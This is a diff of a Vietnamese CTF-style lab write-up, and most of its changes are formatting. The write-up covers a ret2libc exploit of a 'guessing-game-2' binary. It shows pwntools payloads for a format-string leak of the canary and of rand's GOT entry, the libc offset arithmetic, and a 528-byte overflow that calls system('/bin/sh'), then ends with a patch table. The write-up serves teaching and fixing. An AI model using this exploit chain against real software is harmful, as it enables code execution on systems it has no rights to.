+- Ở Pha 5 ta đã biết **ô thứ 7** tương ứng đúng với **4 byte đầu của bộ đệm `winner`**. Giờ ta đặt địa chỉ ô GOT của `rand` (`0x0804bff8`) vào đúng 4 byte đầu đó rồi nối thêm `%7$s`.
+- Vì địa chỉ `0x0804bff8` chứa các byte không thể gõ tay trên bàn phím, từ bước này ta dùng **Python + thư viện `pwntools`** để gửi/nhận dữ liệu tự động:
+  - `p32(x)`: chuyển một số 32-bit thành 4 byte theo thứ tự little-endian.
+  - `u32(b)`: chuyển ngược 4 byte little-endian thành số 32-bit.
 
-- Vì địa chỉ `0x0804bff8` chứa các byte không thể gõ tay trên bàn phím, từ bước này ta dùng **Python + thư viện** `pwntools` để gửi/nhận dữ liệu tự động:
-
-- `p32(x)`: chuyển một số 32-bit thành 4 byte theo thứ tự little-endian.
-
-- `u32(b)`: chuyển ngược 4 byte little-endian thành số 32-bit.
-
-Đặt địa chỉ ô GOT của `rand` (`0x0804bff8`) vào 4 byte đầu của `winner` (ô thứ 7 đã tìm ở Pha 5), rồi nối thêm `%7$s` để `printf` in ra giá trị nằm tại địa chỉ đó:
-
-```
+```python
 GOT_RAND = 0x0804bff8
 payload = p32(GOT_RAND) + b"%7$s"
-# Chuỗi byte thật: b"\\xf8\\xbf\\x04\\x08%7$s"
+# Chuỗi byte thật: b"\xf8\xbf\x04\x08%7$s"
 ```
 
 **Output trả về có cấu trúc:**
 
-```
+```text
 [4 byte đầu]  = chính GOT_RAND bị in lại y nguyên (vì nó là dữ liệu thô, không phải format specifier)
 [4 byte tiếp] = giá trị THẬT nằm tại địa chỉ GOT_RAND = địa chỉ runtime của rand() trong libc
 ```
@@ -441,28 +483,28 @@ payload = p32(GOT_RAND) + b"%7$s"
 - Nếu dùng `%7$x`, `printf` chỉ in lại chính con số `0x0804bff8` (địa chỉ ta vừa nhập vào).
 - Dùng `%7$s`, `printf` sẽ coi `0x0804bff8` là một con trỏ và **in ra dữ liệu đang nằm tại địa chỉ đó** — chính là địa chỉ thật của `rand()` trong `libc`.
 
-### Bước 3 — Suy ra `libc_base`
+#### Bước 3 — Suy ra `libc_base`
 
 ```python
 rand_runtime = u32(output[4:8])
 libc_base = rand_runtime - 0x405c0   # 0x405c0 = offset cua rand trong libc (Pha 2)
 ```
 
-Vì `rand_runtime = libc_base + offset_cố_định`, nên `libc_base` phải là **bội số của** `0x1000` nếu phép tính đúng (hệ quả trực tiếp từ cơ chế ASLR đã phân tích ở Pha 2).
+Vì `rand_runtime = libc_base + offset_cố_định`, nên `libc_base` phải là **bội số của `0x1000`** nếu phép tính đúng (hệ quả trực tiếp từ cơ chế ASLR đã phân tích ở Pha 2).
 
-## Kết luận
+### Kết luận
 
 Thay vì mò ngẫu nhiên trên stack, ta chỉ cần đặt địa chỉ ô GOT cố định của `rand` (`0x0804bff8`) vào đầu input, dùng `%7$s` để đọc ra địa chỉ thật của `rand()` trong `libc`, rồi trừ đi offset `0x405c0` là tính được chính xác `libc_base`.
 
 **Full RELRO không chặn được cách này** vì nó chỉ khóa quyền **ghi**, còn ta chỉ cần **đọc** bảng GOT.
 
-## Kiểm chứng
+### Kiểm chứng
 
 Gửi payload trên qua `pwntools`, tách 4 byte sau header để tính `libc_base`, rồi so sánh trực tiếp với dòng đầu tiên của `libc.so.6` trong `/proc/<pid>/maps`:
 
 Trên Linux, file ảo `/proc/<pid>/maps` (với `<pid>` là mã số của tiến trình đang chạy) liệt kê bản đồ địa chỉ thật của mọi vùng nhớ và thư viện đã nạp vào RAM. Ta đọc dòng đầu tiên của `libc.so.6` trong file này để lấy **địa chỉ gốc thật** làm đáp án đối chiếu với con số `libc_base` vừa tính được.
 
-```
+```text
 rand_runtime       = 0xf7ced5c0
 computed libc_base = 0xf7cad000
 real libc_base     = 0xf7cad000  (from /proc/14961/maps)
@@ -474,13 +516,13 @@ Hai con số khớp nhau hoàn toàn và chia hết cho `0x1000`, xác nhận k�
 
 ---
 
-# PHA 7 — TÍNH ĐỊA CHỈ `system()`, `exit()`, `"/bin/sh"`
+## PHA 7 — TÍNH ĐỊA CHỈ `system()`, `exit()`, `"/bin/sh"`
 
-## Đặt vấn đề
+### Đặt vấn đề
 
 Có `libc_base`, cần biết offset tĩnh của 3 mục tiêu để tính địa chỉ runtime thật.
 
-## Phân tích
+### Phân tích
 
 ```bash
 tophuongdat@DESKTOP-AJJM6D1:~/software_labs$ readelf -s libc.so.6 | grep -E " (system|exit)@@"
@@ -497,7 +539,7 @@ tophuongdat@DESKTOP-AJJM6D1:~/software_labs$ strings -a -t x libc.so.6 | grep "/
 
 - `strings -t x`: quét toàn bộ chuỗi in được trong file, in kèm offset hex. `"/bin/sh"` không phải symbol (không phải hàm/biến có tên), chỉ là **dữ liệu chuỗi thô** glibc giữ sẵn trong `.rodata` để dùng nội bộ — nên không nằm trong bảng symbol, phải dò bằng `strings`.
 
-## Kết luận
+### Kết luận
 
 ```python
 OFFSET_SYS   = 0x4f8e0
@@ -509,19 +551,22 @@ func_exit   = libc_base + OFFSET_EXIT
 binsh       = libc_base + OFFSET_BINSH
 ```
 
-![Sơ đồ cộng offset từ cùng một libc_base](./report.assets/image-10.png)*Nói dễ hiểu: giống như biết địa chỉ đầu con đường (*`libc_base`*), chỉ cần cộng thêm khoảng cách cố định từ đầu đường là tìm đúng nhà của* `system`*,* `exit` *và* `"/bin/sh"`*.*
+![Sơ đồ cộng offset từ cùng một libc_base](./report.assets/image-10.png)
+
+*Nói dễ hiểu: giống như biết địa chỉ đầu con đường (`libc_base`), chỉ cần cộng thêm khoảng cách cố định từ đầu đường là tìm đúng nhà của `system`, `exit` và `"/bin/sh"`.*
 
 ---
 
-# PHA 8 — XÁC ĐỊNH OFFSET TRÀN BỘ ĐỆM TỚI RETURN ADDRESS
+## PHA 8 — XÁC ĐỊNH OFFSET TRÀN BỘ ĐỆM TỚI RETURN ADDRESS
 
-## Đặt vấn đề
+### Đặt vấn đề
 
 Để ghi đè chính xác return address của `win()` bằng `func_system`, cần biết **chính xác** cần tràn bao nhiêu byte trước khi chạm return address. Công thức "chuẩn" hay thấy (`BUFSIZE + 4 canary + 4 saved-EBP`) **có thể sai** nếu trình biên dịch chèn thêm gì đó — cần kiểm tra bằng thực nghiệm, không đoán.
 
-## Phân tích
+### Phân tích
 
-Đọc lại disassembly đầy đủ của `win()` (phần prologue/epilogue):
+<details open>
+<summary>Disassembly phần prologue/epilogue của <code>win()</code></summary>
 
 ```asm
 0804931e <win>:
@@ -544,7 +589,9 @@ binsh       = libc_base + OFFSET_BINSH
  80493ae: ret
 ```
 
-Vì hàm có `push ebx` layout stack thật là:
+</details>
+
+Vì hàm có `push ebx`, layout stack thật là:
 
 | Vùng | Vị trí theo `ebp` | Vị trí tính từ đầu `winner` | Kích thước |
 | --- | --- | --- | --- |
@@ -553,17 +600,21 @@ Vì hàm có `push ebx` layout stack thật là:
 | padding (trình biên dịch chèn) | `ebp - 0x08` → `ebp - 0x05` | `516 .. 519` | 4 byte |
 | saved `ebx` | `ebp - 0x04` → `ebp - 0x01` | `520 .. 523` | 4 byte |
 | saved `ebp` | `ebp + 0x00` → `ebp + 0x03` | `524 .. 527` | 4 byte |
-| **return address** | `ebp + 0x04` **→** `ebp + 0x07` | `528 .. 531` | **4 byte ← mục tiêu ghi đè** |
+| **return address** | **`ebp + 0x04` → `ebp + 0x07`** | **`528 .. 531`** | **4 byte ← mục tiêu ghi đè** |
 
 → Tổng offset tới return address = **528 byte**, **không phải 520** như công thức "chuẩn".
 
-### Hình dung trực quan
+#### Hình dung trực quan
 
-![](./report.assets/image-6.png)Khi `win()` chạy lệnh `ret`, CPU "lấy" đúng 4 byte tại vị trí `RETURN ADDR` và nhảy tới đó — nếu ta đã ghi `func_system` vào đúng ô này, CPU sẽ nhảy thẳng vào hàm `system()` của libc, với 2 ô ngay sau nó được `system()` hiểu đúng theo quy ước gọi hàm x86 (xem sơ đồ payload cuối cùng ở PHA 9).
+![Sơ đồ layout stack hàm win()](./report.assets/image-6.png)
 
-**Vì sao không thể đoán theo công thức** `512 + 4 + 4 = 520`**?** Lần thử đầu với offset `520` đã bị lệch đúng 8 byte: `func_system` đè vào `saved ebx`, `func_exit` đè vào `saved ebp`, còn chuỗi `"/bin/sh"` (`binsh`) lại rơi trúng ô `return address` → chương trình `SIGSEGV` ngay khi `win()` thực hiện `ret`. Đo lại bằng `objdump` mới thấy đủ `padding` + `saved ebx` nên offset thật phải là `528`.
+Khi `win()` chạy lệnh `ret`, CPU "lấy" đúng 4 byte tại vị trí `RETURN ADDR` và nhảy tới đó — nếu ta đã ghi `func_system` vào đúng ô này, CPU sẽ nhảy thẳng vào hàm `system()` của libc, với 2 ô ngay sau nó được `system()` hiểu đúng theo quy ước gọi hàm x86 (xem sơ đồ payload cuối cùng ở PHA 9).
 
-## Kết luận
+> [!WARNING]
+> **Vì sao không thể đoán theo công thức `512 + 4 + 4 = 520`?**
+> Lần thử đầu với offset `520` đã bị lệch đúng 8 byte: `func_system` đè vào `saved ebx`, `func_exit` đè vào `saved ebp`, còn chuỗi `"/bin/sh"` (`binsh`) lại rơi trúng ô `return address` → chương trình `SIGSEGV` ngay khi `win()` thực hiện `ret`. Đo lại bằng `objdump` mới thấy đủ `padding` + `saved ebx` nên offset thật phải là `528`.
+
+### Kết luận
 
 ```python
 BUFSIZE        = 512
@@ -572,20 +623,20 @@ PADDING_TO_RET = 528   # buffer(512) + canary(4) + gap(4) + saved_ebx(4) + saved
 
 ---
 
-# PHA 9 — RÁP PAYLOAD, THỰC THI VÀ KIỂM CHỨNG CUỐI CÙNG
+## PHA 9 — RÁP PAYLOAD, THỰC THI VÀ KIỂM CHỨNG CUỐI CÙNG
 
-## Đặt vấn đề
+### Đặt vấn đề
 
 Tổng hợp mọi dữ liệu đã leak và tính được (canary, `func_system`, `func_exit`, `binsh`, offset 528) thành 1 payload tràn bộ đệm hoàn chỉnh.
 
-## Phân tích
+### Phân tích
 
 Thông thường trên x86, khi gọi một hàm bằng lệnh `call`, CPU sẽ tự động đẩy return address lên stack trước khi nhảy vào hàm. Bên trong hàm đó, nó luôn mặc định:
 
 - `[ebp + 4]` là **return address** (nơi quay về sau khi chạy xong).
 - `[ebp + 8]` là **tham số thứ nhất**.
 
-Tuy nhiên, trong bài này ta **không gọi** `system()` **bằng** `call` mà nhảy thẳng vào nó qua lệnh `ret` của `win()` — nên **không có bước tự đẩy return address**. Để `system("/bin/sh")` vẫn chạy trơn tru và không bị crash khi kết thúc, ta phải **tự xếp sẵn 2 ô ngay sau** `func_system` để giả lập lại đúng khung stack như thể `system()` vừa được gọi bình thường:
+Tuy nhiên, trong bài này ta **không gọi `system()` bằng `call`** mà nhảy thẳng vào nó qua lệnh `ret` của `win()` — nên **không có bước tự đẩy return address**. Để `system("/bin/sh")` vẫn chạy trơn tru và không bị crash khi kết thúc, ta phải **tự xếp sẵn 2 ô ngay sau `func_system`** để giả lập lại đúng khung stack như thể `system()` vừa được gọi bình thường:
 
 - Ô ngay sau `func_system` (sẽ là `[ebp + 4]` của `system`) → đặt `exit()` làm return address giả, để chương trình thoát sạch.
 - Ô kế tiếp (sẽ là `[ebp + 8]` của `system`) → đặt `"/bin/sh"` làm tham số thứ nhất cho `system()`.
@@ -604,25 +655,23 @@ payload += p32(binsh)            # [tham so dau cua system()] -> "/bin/sh"
 ```
 
 - `func_system` thế chỗ return address của `win()` → khi `win()` `ret`, CPU nhảy thẳng vào `system()`.
-
 - `func_exit` nằm ngay sau, đóng vai trò "return address" mà `system()` sẽ `ret` về sau khi chạy xong → thoát chương trình sạch sẽ thay vì crash.
-
 - `binsh` là tham số đầu tiên `system()` đọc từ stack → `system("/bin/sh")`.
 
-  ![](./report.assets/image-8.png)
+![Sơ đồ cấu trúc payload ret2libc](./report.assets/image-8.png)
 
-## Kết luận
+### Kết luận
 
-Toàn bộ chain khai thác (file hoàn chỉnh: `exploit.py`):
+Toàn bộ chain khai thác (file hoàn chỉnh: [`exploit.py`](./exploit.py)):
 
 1. Gửi `-2623` → vào `win()` lần 1, gửi `%135$x` để leak **Canary**.
 2. Gửi lại `-2623` → vào `win()` lần 2, gửi `p32(GOT_RAND) + b"%7$s"` để leak địa chỉ `rand()` rồi tính `libc_base`.
 3. Tính `func_system`, `func_exit`, `binsh` từ `libc_base` + offset tĩnh.
 4. Gửi lại `-2623` → vào `win()` lần 3, gửi payload tràn bộ đệm `528 + 12` byte để gọi `system("/bin/sh")` và thoát bằng `exit()`.
 
-## Kiểm chứng
+### Kiểm chứng
 
-Chạy trực tiếp `exploit.py` với bộ thư viện đi kèm bài (`guessing-game-2-ld-linux.so.2` + `libc.so.6`). *(Log đã lược bỏ phần* `[DEBUG]` *và checksec của* `pwntools` *để dễ đọc.)*
+Chạy trực tiếp `exploit.py` với bộ thư viện đi kèm bài (`guessing-game-2-ld-linux.so.2` + `libc.so.6`). *(Log đã lược bỏ phần `[DEBUG]` và checksec của `pwntools` để dễ đọc.)*
 
 ```text
 $ source .venv/bin/activate
@@ -649,7 +698,7 @@ $ pwd
 
 ---
 
-# TỔNG KẾT CHUỖI LỖI
+## TỔNG KẾT CHUỖI LỖI
 
 | \# | Lỗi | Vị trí | Vai trò trong chain |
 | --- | --- | --- | --- |
@@ -657,15 +706,15 @@ $ pwd
 | 2 | Format String | `printf(winner)` | Leak Stack Canary (`%135$x`) + leak địa chỉ libc qua GOT (`%7$s`) |
 | 3 | Buffer Overflow | `gets(winner)` | Ghi đè return address, dựng payload ret2libc |
 
-Thiết kế `while(1)` trong `main()` là điều kiện cho phép tách lỗi #2 (do thám) và lỗi #3 (tấn công) thành 2 lần gọi `win()` riêng biệt trong cùng 1 tiến trình, mà không mất giá trị đã leak.
+Thiết kế `while(1)` trong `main()` là điều kiện cho phép tách lỗi #2 (do thám) và lỗi #3 (tấn công) thành các lần gọi `win()` riêng biệt trong cùng 1 tiến trình, mà không mất giá trị đã leak.
 
 ---
 
-# **BÀI HỌC BẢO MẬT & CÁCH VÁ**
+## BÀI HỌC BẢO MẬT & CÁCH VÁ
 
 | \# | Lỗi | Cách vá | Tác dụng |
 | --- | --- | --- | --- |
-| 1 | `return rand;` | Sửa thành `return rand();` *(nên gọi thêm* `srand()` *để sinh seed khác nhau mỗi lần chạy)* | Không còn trả về địa chỉ cố định của `rand`, chặn cách đoán thẳng `-2623`. |
+| 1 | `return rand;` | Sửa thành `return rand();` *(nên gọi thêm `srand()` để sinh seed khác nhau mỗi lần chạy)* | Không còn trả về địa chỉ cố định của `rand`, chặn cách đoán thẳng `-2623`. |
 | 2 | `printf(winner);` | Sửa thành `printf("%s", winner);` | `winner` chỉ được in như chuỗi thường, không thể dùng `%x`/`%s` để leak Canary hay `libc`. |
 | 3 | `gets(winner);` | Sửa thành `fgets(winner, BUFSIZE, stdin);` | Giới hạn đúng số byte đọc vào, không cho tràn tới Canary và return address. |
 
